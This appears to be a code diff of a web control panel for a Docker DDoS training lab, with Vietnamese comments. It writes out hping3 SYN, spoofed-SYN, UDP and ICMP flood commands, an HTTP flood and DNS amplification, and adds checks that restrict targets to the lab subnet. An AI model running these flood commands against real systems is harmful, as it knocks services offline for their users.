@@ -6,7 +6,7 @@
 const http = require("http");
 const path = require("path");
 const fs = require("fs");
-const { spawn, exec } = require("child_process");
+const { spawn, exec, execFile } = require("child_process");
 
 // Resolve express & ws from local or ../dashboard/node_modules
 function loadDep(name) {
@@ -33,9 +33,20 @@ function getArg(flag, fallback) {
 }
 
 const PORT = parseInt(getArg("--port", process.env.PORT || "4000"), 10);
-const HOST = getArg("--host", process.env.HOST || "0.0.0.0");
+// Mac dinh chi nghe tren localhost: trang nay DIEU KHIEN tan cong nen khong mo ra LAN.
+const HOST = getArg("--host", process.env.HOST || "127.0.0.1");
 const ROOT_DIR = path.join(__dirname, "..");
-const ATTACKS_DIR = path.join(ROOT_DIR, "attacks");
+
+// ===== Lab Docker: phat tai TU container attacker (khong con sudo tren host) =====
+const VICTIM = getArg("--victim", process.env.VICTIM || "172.30.0.10");
+const ATTACKER = getArg("--attacker", process.env.ATTACKER || "attacker1"); // container phat tai
+const ATTACKER_CONTAINERS = ["attacker1", "attacker2", "attacker3", "attacker4", "attacker5", "attacker6"];
+const LAB_SUBNET = /^172\.30\.0\.\d{1,3}$/;  // chi cho phep target/reflector trong mang lab
+
+// Chi cho phep IP trong mang lab: chong tro tan cong ra IP ngoai VA chong chen tham so '-...'
+function validLabIp(ip) { return typeof ip === "string" && LAB_SUBNET.test(ip.trim()); }
+function clampPps(v) { const n = parseInt(v, 10); return Number.isFinite(n) ? Math.min(5000, Math.max(10, n)) : 200; }
+function clampPort(v) { const n = parseInt(v, 10); return Number.isFinite(n) && n > 0 && n < 65536 ? n : 80; }
 
 const app = express();
 app.use(express.json());
@@ -79,18 +90,19 @@ function broadcastStatus() {
 // Kill running attack process & background tools
 function stopCurrentAttack() {
   return new Promise((resolve) => {
-    if (currentProcess) {
+    const proc = currentProcess;   // chup bien cuc bo -> timer khong giet nham tien trinh MOI
+    currentProcess = null;
+    if (proc) {
       try {
-        currentProcess.kill("SIGINT");
-        setTimeout(() => {
-          try { currentProcess.kill("SIGKILL"); } catch (e) {}
-        }, 500);
+        proc.kill("SIGINT");
+        setTimeout(() => { try { proc.kill("SIGKILL"); } catch (e) {} }, 500);
       } catch (e) {}
-      currentProcess = null;
     }
-
-    // Force cleanup any remaining tools on machine
-    exec("sudo pkill -f hping3; sudo pkill -f http_flood.py; sudo pkill -f dns_amp.py", () => {
+    // Dung moi cong cu tan cong BEN TRONG cac container attacker (ten container co dinh -> an toan)
+    const killIn = ATTACKER_CONTAINERS
+      .map((c) => `docker exec ${c} pkill -f 'hping3|http_flood.py|dns_amp.py' 2>/dev/null`)
+      .join("; ");
+    exec(killIn + "; true", () => {
       if (activeScenario) {
         addLog("warn", `[DỪNG] Đã ngắt kịch bản ${activeScenario.name} (${activeScenario.desc}). Hệ thống về IDLE.`);
       }
@@ -104,9 +116,10 @@ function stopCurrentAttack() {
 // -------------------------------------------------------------
 // Environment Check Helpers
 // -------------------------------------------------------------
+// Kiem tra cong cu BEN TRONG container attacker (ten cong cu la hang so trong code -> an toan)
 function checkBinary(name) {
   return new Promise((resolve) => {
-    exec(`which ${name}`, (err, stdout) => {
+    execFile("docker", ["exec", ATTACKER, "sh", "-c", `command -v ${name}`], (err, stdout) => {
       resolve(!err && !!(stdout || "").trim());
     });
   });
@@ -114,81 +127,54 @@ function checkBinary(name) {
 
 function checkPythonModule(mod) {
   return new Promise((resolve) => {
-    exec(`python3 -c "import ${mod}" 2>/dev/null`, (err) => {
-      resolve(!err);
-    });
+    execFile("docker", ["exec", ATTACKER, "python3", "-c", `import ${mod}`], (err) => resolve(!err));
   });
 }
 
 async function performEnvironmentCheck(logToWeb = true) {
-  const hasHping3 = await checkBinary("hping3");
-  const hasPython3 = await checkBinary("python3");
-  const hasScapy = await checkPythonModule("scapy");
-
+  // Container attacker chua chay / docker loi?
+  const up = await new Promise((r) => execFile("docker", ["inspect", "-f", "{{.State.Running}}", ATTACKER], (e, o) => r(!e && (o || "").trim() === "true")));
+  if (!up) {
+    if (logToWeb) {
+      addLog("err", `❌ [MÔI TRƯỜNG] Không thấy container '${ATTACKER}' đang chạy.`);
+      addLog("info", "👉 Khởi động lab: docker compose up -d --build");
+    }
+    return { ok: false, missing: ["container"], installCmd: "docker compose up -d --build" };
+  }
   const missing = [];
-  if (!hasHping3) {
-    missing.push({
-      tool: "hping3",
-      pkg: "hping3",
-      scenarios: "A (SYN Direct), B (SYN Spoof), U (UDP Flood), I (ICMP Ping)",
-    });
-  }
-  if (!hasPython3) {
-    missing.push({
-      tool: "python3",
-      pkg: "python3",
-      scenarios: "C (HTTP Flood), DNS (DNS Amplification)",
-    });
-  }
-  if (!hasScapy) {
-    missing.push({
-      tool: "scapy",
-      pkg: "python3-scapy",
-      scenarios: "DNS (DNS Amplification)",
-    });
-  }
+  if (!(await checkBinary("hping3"))) missing.push("hping3");
+  if (!(await checkBinary("python3"))) missing.push("python3");
+  if (!(await checkPythonModule("scapy"))) missing.push("scapy");
 
   if (missing.length === 0) {
-    if (logToWeb) {
-      addLog("success", "✅ [MÔI TRƯỜNG SẴN SÀNG] Đã kiểm tra đầy đủ công cụ: hping3, python3, scapy. Có thể phát tải toàn bộ 6 kịch bản.");
-    }
+    if (logToWeb) addLog("success", `✅ [MÔI TRƯỜNG SẴN SÀNG] Container ${ATTACKER} đã có hping3, python3, scapy. Phát tải được cả 6 kịch bản vào ${VICTIM}.`);
     return { ok: true, missing: [] };
   }
-
-  const pkgList = missing.map((m) => m.pkg).join(" ");
   if (logToWeb) {
-    addLog("warn", "════════════════════════════════════════════════════════════════");
-    addLog("warn", "⚠️ [KIỂM TRA HỆ THỐNG] Phát hiện máy Attacker này còn thiếu công cụ:");
-    missing.forEach((m) => {
-      addLog("err", `   ❌ Thiếu '${m.tool}' ➔ Cần cho: ${m.scenarios}`);
-    });
-    addLog("info", "👉 LỆNH CÀI ĐẶT NHANH (Mở terminal máy này và chạy lệnh sau):");
-    addLog("warn", `   sudo apt update && sudo apt install -y ${pkgList}`);
-    addLog("info", "   (Sau khi cài xong, bấm lại nút kịch bản để chạy ngay mà không cần restart)");
-    addLog("warn", "════════════════════════════════════════════════════════════════");
+    addLog("warn", `⚠️ [KIỂM TRA] Container ${ATTACKER} còn thiếu: ${missing.join(", ")}.`);
+    addLog("info", "👉 Dựng lại image lab: docker compose up -d --build");
   }
-
-  return { ok: false, missing, installCmd: `sudo apt update && sudo apt install -y ${pkgList}` };
+  return { ok: false, missing, installCmd: "docker compose up -d --build" };
 }
 
 // 1. Pre-flight Target Check (Ping + HTTP Probe)
 app.post("/api/check", (req, res) => {
   const target = (req.body.target || "").trim();
-  const port = parseInt(req.body.port || "80", 10);
+  const port = clampPort(req.body.port);
 
-  if (!target) {
-    return res.status(400).json({ ok: false, error: "Vui lòng nhập IP mục tiêu" });
+  if (!validLabIp(target)) {
+    return res.status(400).json({ ok: false, error: "Target phải là IP trong mạng lab 172.30.0.0/24 (vd 172.30.0.10)" });
   }
 
-  // Bước 1: Ping thử nghiệm L2/L3 mạng nội bộ
-  const pingCmd = `ping -c 1 -W 1 ${target}`;
-  exec(pingCmd, (pingErr, pingStdout) => {
-    let pingOk = !pingErr;
+  // Buoc 1: Do kha nang ket noi TU container attacker bang hping3 ICMP (image khong co 'ping').
+  // execFile (khong qua shell) + target da kiem -> khong the chen lenh.
+  execFile("docker", ["exec", ATTACKER, "hping3", "--icmp", "-c", "1", target], { timeout: 3000 }, (pingErr, pingStdout, pingStderr) => {
+    const out = (pingStdout || "") + (pingStderr || "");
+    const recv = out.match(/(\d+)\s+packets received/);
+    const pingOk = recv ? parseInt(recv[1], 10) > 0 : !pingErr;
     let pingMs = null;
-    if (pingOk) {
-      const match = pingStdout.match(/time=([0-9.]+)\s*ms/);
-      if (match) pingMs = parseFloat(match[1]);
-    }
+    const m = out.match(/rtt=([0-9.]+)/);
+    if (m) pingMs = parseFloat(m[1]);
 
     // Bước 2: Thử HTTP GET tới máy chủ Web Victim
     const t0 = Date.now();
@@ -247,93 +233,66 @@ app.post("/api/check", (req, res) => {
 
 // 2. Start Test Scenario
 app.post("/api/attack/start", async (req, res) => {
-  const { scenario, target, port = 80, reflector = "172.30.0.30", pps = 200 } = req.body;
-  if (!target) {
-    return res.status(400).json({ ok: false, error: "Thiếu IP mục tiêu (target)" });
+  const scenario = req.body.scenario;
+  const target = (req.body.target || VICTIM).trim();
+  const port = clampPort(req.body.port);
+  const reflector = (req.body.reflector || "172.30.0.30").trim();
+  const pps = clampPps(req.body.pps);
+
+  // Khoa muc tieu trong mang lab -> khong the tro tan cong ra IP ngoai (an toan + dung Docker-only)
+  if (!validLabIp(target)) {
+    return res.status(400).json({ ok: false, error: `Target "${target}" ngoài mạng lab 172.30.0.0/24. Chỉ tấn công victim ${VICTIM} của lab.` });
+  }
+  if (scenario === "DNS" && !validLabIp(reflector)) {
+    return res.status(400).json({ ok: false, error: `Reflector "${reflector}" ngoài mạng lab 172.30.0.0/24.` });
   }
 
-  // 0. Kiểm tra công cụ cần thiết trước khi khởi chạy
-  if (["A", "B", "U", "I"].includes(scenario)) {
-    const hasHping3 = await checkBinary("hping3");
-    if (!hasHping3) {
-      addLog("err", `❌ [LỖI THIẾU CÔNG CỤ] Kịch bản ${scenario} yêu cầu 'hping3' nhưng máy chưa cài đặt!`);
-      addLog("info", "👉 Lệnh cài đặt nhanh: sudo apt update && sudo apt install -y hping3");
-      addLog("info", `   (Cài xong bấm lại nút kịch bản ${scenario} là chạy được ngay)`);
-      return res.status(400).json({
-        ok: false,
-        error: "Máy Attacker chưa cài đặt 'hping3'. Vui lòng mở terminal chạy: sudo apt install -y hping3",
-      });
-    }
-  } else if (scenario === "C") {
-    const hasPython3 = await checkBinary("python3");
-    if (!hasPython3) {
-      addLog("err", `❌ [LỖI THIẾU CÔNG CỤ] Kịch bản C yêu cầu 'python3'! Vui lòng chạy: sudo apt install -y python3`);
-      return res.status(400).json({
-        ok: false,
-        error: "Máy Attacker chưa cài đặt 'python3'. Vui lòng chạy: sudo apt install -y python3",
-      });
-    }
-  } else if (scenario === "DNS") {
-    const hasPython3 = await checkBinary("python3");
-    const hasScapy = await checkPythonModule("scapy");
-    if (!hasPython3 || !hasScapy) {
-      const missingPkg = !hasPython3 ? "python3 python3-scapy" : "python3-scapy";
-      addLog("err", `❌ [LỖI THIẾU THƯ VIỆN] Kịch bản DNS Amplification yêu cầu Scapy (${missingPkg})!`);
-      addLog("info", `👉 Lệnh cài đặt nhanh: sudo apt update && sudo apt install -y ${missingPkg}`);
-      return res.status(400).json({
-        ok: false,
-        error: `Máy Attacker thiếu thư viện Scapy. Vui lòng chạy: sudo apt install -y ${missingPkg}`,
-      });
-    }
+  // Kiem tra container attacker co du cong cu (tools nam san trong image)
+  if (["A", "B", "U", "I"].includes(scenario) && !(await checkBinary("hping3"))) {
+    addLog("err", `❌ Container ${ATTACKER} chưa có 'hping3'. Dựng lại lab: docker compose up -d --build`);
+    return res.status(400).json({ ok: false, error: `Container ${ATTACKER} thiếu hping3 (docker compose up -d --build)` });
+  }
+  if (["C", "DNS"].includes(scenario) && !(await checkBinary("python3"))) {
+    addLog("err", `❌ Container ${ATTACKER} chưa có 'python3'.`);
+    return res.status(400).json({ ok: false, error: `Container ${ATTACKER} thiếu python3` });
+  }
+  if (scenario === "DNS" && !(await checkPythonModule("scapy"))) {
+    addLog("err", `❌ Container ${ATTACKER} thiếu thư viện scapy.`);
+    return res.status(400).json({ ok: false, error: `Container ${ATTACKER} thiếu scapy` });
   }
 
   await stopCurrentAttack();
 
-  let cmd = [];
-  let name = scenario || "A";
-  let desc = "";
-
-  const us = Math.max(10, Math.floor(1000000 / (pps || 200)));
+  const name = scenario || "A";
+  const us = Math.max(10, Math.floor(1000000 / pps));
+  let desc = "", inner = null;
 
   switch (scenario) {
-    case "A": // L4 TCP SYN Direct (1 nguồn thật)
-      desc = "L4 TCP SYN Flood (Direct 1 nguồn thật)";
-      cmd = ["sudo", "hping3", "-S", "-p", String(port), "-i", `u${us}`, "-q", target];
-      break;
-
-    case "B": // L4 TCP SYN Spoofed (Botnet nhiều nguồn ngẫu nhiên)
-      desc = "L4 TCP SYN Flood (IP Spoofing / Botnet ngẫu nhiên)";
-      cmd = ["sudo", "hping3", "-S", "-p", String(port), "--rand-source", "-i", `u${us}`, "-q", target];
-      break;
-
-    case "C": // L7 HTTP Flood Paced
-      desc = "L7 HTTP Flood (Paced - có điều tiết nhịp)";
-      const httpScript = path.join(ATTACKS_DIR, "http_flood.py");
-      cmd = ["python3", httpScript, target, "-p", String(port), "-t", "20", "--pps", String(pps), "-d", "999999"];
-      break;
-
-    case "U": // L4 UDP Volumetric
+    case "A": // L4 TCP SYN 1 nguon that
+      desc = "L4 TCP SYN Flood (1 nguồn thật)";
+      inner = ["hping3", "-S", "-p", String(port), "-i", `u${us}`, "-q", target]; break;
+    case "B": // L4 TCP SYN gia mao IP (botnet)
+      desc = "L4 TCP SYN Flood (giả mạo IP / botnet)";
+      inner = ["hping3", "-S", "-p", String(port), "--rand-source", "-i", `u${us}`, "-q", target]; break;
+    case "C": // L7 HTTP flood paced (script trong container tai /app)
+      desc = "L7 HTTP Flood (có điều tiết nhịp)";
+      inner = ["python3", "/app/http_flood.py", target, "-p", String(port), "-t", "20", "--pps", String(pps), "-d", "999999"]; break;
+    case "U": // L4 UDP volumetric
       desc = "L4 UDP Volumetric Flood";
-      cmd = ["sudo", "hping3", "--udp", "-p", String(port), "-i", `u${us}`, "-q", target];
-      break;
-
-    case "I": // L3 ICMP Echo Ping Flood
+      inner = ["hping3", "--udp", "-p", String(port), "-i", `u${us}`, "-q", target]; break;
+    case "I": // L3 ICMP ping flood
       desc = "L3 ICMP Ping Flood";
-      cmd = ["sudo", "hping3", "--icmp", "-i", `u${us}`, "-q", target];
-      break;
-
-    case "DNS": // DNS Amplification (Reflection)
-      desc = "DNS Amplification (Reflection qua Reflector)";
-      const dnsScript = path.join(ATTACKS_DIR, "dns_amp.py");
-      const refIp = reflector || "172.30.0.30";
-      cmd = ["sudo", "python3", dnsScript, refIp, "--victim", target, "--pps", String(pps)];
-      break;
-
+      inner = ["hping3", "--icmp", "-i", `u${us}`, "-q", target]; break;
+    case "DNS": // DNS amplification (reflection)
+      desc = "DNS Amplification (reflection qua reflector)";
+      inner = ["python3", "/app/dns_amp.py", reflector, "--victim", target, "--pps", String(pps)]; break;
     default:
       return res.status(400).json({ ok: false, error: `Kịch bản không hợp lệ: ${scenario}` });
   }
 
-  addLog("info", `[KÍCH HOẠT] Khởi chạy ${name} — ${desc} ➔ Target: ${target}:${port} (pps=${pps})`);
+  // Phat tai TU container attacker (docker exec) - khong con sudo tren host
+  const cmd = ["docker", "exec", ATTACKER, ...inner];
+  addLog("info", `[KÍCH HOẠT] ${name} — ${desc} ➔ ${ATTACKER} ⟶ ${target}:${port} (pps=${pps})`);
 
   try {
     currentProcess = spawn(cmd[0], cmd.slice(1), {
@@ -426,7 +385,18 @@ server.listen(PORT, HOST, () => {
   console.log(`  📡 Web Console: http://${HOST === "0.0.0.0" ? "localhost" : HOST}:${PORT}`);
   console.log(`  🛑 Emergency stop: Ctrl+C or Click 'STOP' in Browser`);
   console.log(`=======================================================`);
-  addLog("info", `Bảng điều khiển đã khởi động tại cổng ${PORT}. Sẵn sàng phát tải.`);
+  addLog("info", `Bảng điều khiển đã khởi động tại cổng ${PORT}. Sẵn sàng phát tải (victim lab: ${VICTIM}, container: ${ATTACKER}).`);
   // Tự động kiểm tra công cụ khi khởi động và thông báo lên giao diện
   performEnvironmentCheck(true);
 });
+
+// Dam bao dung moi tan cong trong container khi dong server (Ctrl+C / kill)
+let shuttingDown = false;
+function gracefulExit() {
+  if (shuttingDown) return;
+  shuttingDown = true;
+  stopCurrentAttack().finally(() => process.exit(0));
+  setTimeout(() => process.exit(0), 2000); // chot cung neu docker exec treo
+}
+process.on("SIGINT", gracefulExit);
+process.on("SIGTERM", gracefulExit);
